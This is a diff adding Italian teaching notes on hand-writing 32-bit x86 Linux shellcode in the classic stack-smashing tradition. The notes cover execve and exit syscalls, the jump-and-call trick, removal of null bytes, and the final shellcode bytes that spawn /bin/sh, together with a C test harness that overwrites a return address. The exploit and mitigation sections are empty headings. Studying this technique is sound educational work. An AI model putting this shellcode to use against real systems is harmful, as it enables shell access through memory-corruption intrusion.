@@ -153,6 +153,8 @@ metti definizione execve
 ```
 
 ```
+#include<stdio.h>
+
 void main() {
         char *name[2];
 
@@ -224,11 +226,217 @@ In estrema sintesi, vogliamo lanciare execve direttamente in Assembly.
 Ma dobbiamo considerare anche come ritornare dall'invocazione in maniera pulita.
 
 ### exit
+```
+#include <stdio.h>
+
+void main() {
+        exit(0);
+}
+```
+```
+(gdb) disassemble _exit
+Dump of assembler code for function _exit:
+0x800034c <_exit>:      pushl  %ebp                      //function prologue
+0x800034d <_exit+1>:    movl   %esp,%ebp                 //function prologue
+0x800034f <_exit+3>:    pushl  %ebx                      //function prologue (callee-saved, ricorda le calling conventions)
+0x8000350 <_exit+4>:    movl   $0x1,%eax                 // carica 1 in EAX
+0x8000355 <_exit+9>:    movl   0x8(%ebp),%ebx            /* carica l'exit code (il parametro passante dal callee,
+                                                            in questo caso 0, gia caricato sopra EBP) in EBX */
+0x8000358 <_exit+12>:   int    $0x80                     // int 0x80
+...                                                      // istruzioni al ritorno che non ci interessano
+End of assembler dump.
+```
+
+La lista di passi ora è:
+1. avere una stringa `"/bin/sh"` da qualche parte in memoria, e una word NULL all'indirizzo subito successivo (name[0] e name[1])
+2. avere l'indirizzo di tale stringa (l'indirizzo di NULL tanto è quello immediatamente successivo)
+3. copiare 11 ($0xb) in EAX (come in `<__execve+4>`)
+4. copiare l'indirizzo dell'indirizzo di tale stringa in EBX (come in `<__execve+9>`)
+5. copiare l'indirizzo di tale stringa in ECX (come in `<__execve+12>`)
+6. copiare l'indirizzo della word NULL (immediatamente successiva) in EDX (come in `<__execve+15>`)
+7. eseguire `int $0x80`
+8. copiare 0x1 in EAX
+9. copiare 0x0 in EBX (uscita pulita)
+10. eseguire `int $0x80`
+
+Iniziamo a tradurlo in assembly:
+```
+movl   string_addr,string_addr_addr #1.
+movb   $0x0,null_byte_addr          #1.
+movl   $0x0,null_addr               #2.
+movl   $0xb,%eax                    #3.
+movl   string_addr,%ebx             #4.
+leal   string_addr,%ecx             #5.
+leal   null_string,%edx             #6.
+int    $0x80                        #7.
+movl   $0x1, %eax                   #8.
+movl   $0x0, %ebx                   #9.
+int    $0x80                        #10.
+/bin/sh string goes here.           
+```
+
+Il problema che abbiamo ora è che non sappiamo quale spazio di indirizzi di memoria verrà assegnato a questo codice, né sappiamo l'indirizzo di `"/bin/sh"` (sappiamo solo che sarà appena dopo).
 
 ### Jump & Call
+La soluzione è la cosiddetta tecnica Jump & Call: saltare di un certo offset ad un'istruzione CALL. Questa [pusha automaticamente l'indirizzo della prossima istruzione (il contenuto di EIP) sullo stack](/x86/x86_ISA.md#istruzioni-di-controllo) Ma se noi abbiamo messo come prossima istruzione dopo CALL proprio la stringa `"/bin/sh"`, di fatto abbiamo sullo stack proprio l'indirizzo ad essa. A questo punto ci basta fare una `pop` in un registro a scelta. In sintesi:
+```
+ 
+  |------- jmp OFFSET_TO_CALL
+  |        popl %ESI           <-----|    //in ESI ora c'è l'indirizzo della stringa
+1:|                                  |2:
+  |                                  |
+  |------> call OFFSET_TO_POP -------|
+           .string \"/bin/sh\"
+
+```
+Calcolando gli offset in esadecimale, otteniamo:
+```
+jmp 0x2a               # 5 bytes
+popl %esi              # 1 byte, conta l'offset da qui
+movl %esi,0x8(%esi)    # 3 bytes
+movb $0x0,0x7(%esi)    # 4 bytes
+movl $0x0,0xc(%esi)    # 7 bytes
+movl $0xb,%eax         # 5 bytes
+movl %esi,%ebx         # 2 bytes
+leal 0x8(%esi),%ecx    # 3 bytes
+leal 0xc(%esi),%edx    # 3 bytes
+int $0x80              # 2 bytes
+movl $0x1, %eax        # 5 bytes
+movl $0x0, %ebx        # 5 bytes
+int $0x80              # 2 bytes -> tot. 42 byte  = 0x2A in hex.
+call -0x2f             # 5 bytes -> -47 in decimale, 42 + 5
+.string \"/bin/sh\"      # 8 bytes
+```
+Il passaggio finale sarebbe (salvarlo come file.asm e) compilare questo codice direttamente in assembly, in modo da recuperare il codice macchina:
+```
+$ as --32 shellcode.asm -o shellcode.out
+$ objdump -d shellcode.out
+shellcode:     file format elf32-i386
+
+
+Disassembly of section .text:
+
+00000000 <.text>:
+ 0:    e9 26 00 00 00        jmp 0x2a
+ 5:    5e                    pop %esi
+ 6:    89 76 08              mov %esi,0x8(%esi)
+ 9:    c6 46 07 00           movb $0x0,0x7(%esi)
+ d:    c7 46 0c 00 00 00 00  movl $0x0,0xc(%esi)
+ 14:   b8 0b 00 00 00        mov $0xb,%eax
+ 19:   89 f3                 mov %esi,%ebx
+ 1b:   8d 4e 08              lea 0x8(%esi),%ecx
+ 1e:   8d 56 0c              lea 0xc(%esi),%edx
+ 21:   cd 80                 int $0x80
+ 23:   b8 01 00 00 00        mov $0x1,%eax
+ 28:   bb 00 00 00 00        mov $0x0,%ebx
+ 2d:   cd 80                 int $0x80
+ 2f:   e8 cd ff ff ff        call 0x1
+ 34:   2f                    das
+ 35:   62 69 6e              bound %ebp,0x6e(%ecx)
+ 38:   2f                    das
+ 39:   73 68                 jae 0xa3
+```
+
+> **Nota bene**: provare per credere! Viene sempre generato lo stesso codice macchina (compilando come sopra, 32 bit).
+
+> **Nota bene**: dall'istruzione +2f in poi (inclusa) non ci interessa più, in quanto accoderemo direttamente la stringa "/bin/sh".
+
+La sequenza di codice macchina la possiamo fornire come stringa ad un programma di test, ma abbiamo ancora un problema: la presenza degli 0, che interrompono la stringa (carattere terminatore `\0`).
 
 ### 0 Problem
+Il problema della presenza degli 0 è risolvibile cercando di sostituire tutte le istruzioni che li introducono con analoghe. Di fatto, rimuovere qualsiasi immediate $0x0 dal codice assembly:
+- le istruzioni:
+  ```
+  9: movb   $0x0,0x7(%esi)
+  d: movl   $0x0,0xc(%esi) 
+  ```
+  diventano:
+  ```
+  xorl   %eax,%eax       # xor con se stesso, uguale a 0
+  movb   %eax,0x7(%esi)  
+  movl   %eax,0xc(%esi)
+  ```
+- l'istruzione:
+  ```
+  14: mov $0xb,%eax
+  ```
+  diventa:
+  ```
+  movb   $0xb,%al  # registro corto
+  ```
+- le istruzioni:
+  ```
+  23: movl   $0x1, %eax                    
+  28: movl   $0x0, %ebx                    
+  ```
+  diventano:
+  ``` 
+  xorl   %ebx,%ebx
+  movl   %ebx,%eax  # prima carica ebx
+  inc    %eax       # istruzione "incrementa di 1 eax" 
+  ```
+Il risultato, ricompilando come sopra, è:
+```
+jmp 0x21 # 2 bytes
+popl %esi # 1 byte
+movl %esi,0x8(%esi) # 3 bytes
+xorl %eax,%eax # 2 bytes
+movb %eax,0x7(%esi) # 3 bytes
+movl %eax,0xc(%esi) # 3 bytes
+movb $0xb,%al # 2 bytes
+movl %esi,%ebx # 2 bytes
+leal 0x8(%esi),%ecx # 3 bytes
+leal 0xc(%esi),%edx # 3 bytes
+int $0x80 # 2 bytes
+xorl %ebx,%ebx # 2 bytes
+movl %ebx,%eax # 2 bytes
+inc %eax # 1 byte
+int $0x80 # 2 bytes
+call -0x20 # 5 bytes
+.string "/bin/sh" # 8 bytes
+```
+```
+0:    eb 1f            jmp 0x21                    \xeb\x1f
+2:    5e               pop %esi                    \x5e
+3:    89 76 08         mov %esi,0x8(%esi)          \x89\x76\x08
+6:    31 c0            xor %eax,%eax               \x31\xc0
+8:    88 46 07         mov %al,0x7(%esi)           \x88\x46\x07
+b:    89 46 0c         mov %eax,0xc(%esi)          \x89\x46\x0c
+e:    b0 0b            mov $0xb,%al                \xb0\x0b
+10:   89 f3            mov %esi,%ebx               \x89\xf3
+12:   8d 4e 08         lea 0x8(%esi),%ecx          \x8d\x4e\x08
+15:   8d 56 0c         lea 0xc(%esi),%edx          \x8d\x56\x0c
+18:   cd 80            int $0x80                   \xcd\x80
+1a:   31 db            xor %ebx,%ebx               \x31\xdb
+1c:   89 d8            mov %ebx,%eax               \x89\xd8
+1e:   40               inc %eax                    \x40
+1f:   cd 80            int $0x80                   \xcd
+21:   e8 dc ff ff ff   call 0x2                    \x80\xe8\xdc\xff\xff\xff
+[/bin/sh removed for brevity]                      /bin/sh
+```
+Ora, possiamo testare il tutto:
+```
+char shellcode[] =
+ "\xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b"
+ "\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd"
+ "\x80\xe8\xdc\xff\xff\xff/bin/sh";
 
+void main(){
+    int *ret;
+    ret = (int *)&ret + 2;
+    (*ret) = (int)shellcode;
+}
+```
+
+> **Nota bene**: questo codice nelle versioni moderne di Linux NON FUNZIONA: shellcode viene allocato nella sezione .data che non è eseguibile. Si può verificare con gdb che almeno raggiunge l'inizio dello shellcode, ma poi l'esecuzione va in Segmentantion fault.
+
+## Fase 3: exploit
+
+## Metodo alternativo 1:
+
+## Metodo alternativo 2:
+
+## Mitigazioni
 
 
 ---
